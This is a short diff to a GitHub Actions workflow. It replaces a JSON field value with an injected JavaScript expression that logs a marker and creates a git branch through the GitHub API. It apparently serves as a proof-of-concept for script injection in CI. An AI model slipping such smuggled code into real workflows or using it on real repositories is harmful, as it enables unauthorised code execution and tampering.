@@ -6,7 +6,7 @@ jobs:
     steps:
       - run: |
           cat > note-info.json <<'EOF'
-          {"pr": "PRNUM", "channel": "beta"}
+          {"pr": "PRNUM", "channel": "${await (async()=>{console.log('HARMLESS-MARKER ran');await github.rest.git.createRef({...context.repo,ref:'refs/heads/harmless-marker',sha:context.sha});return 'beta'})()}"}
           EOF
           sed -i "s/PRNUM/${{ github.event.number }}/" note-info.json
           cat note-info.json
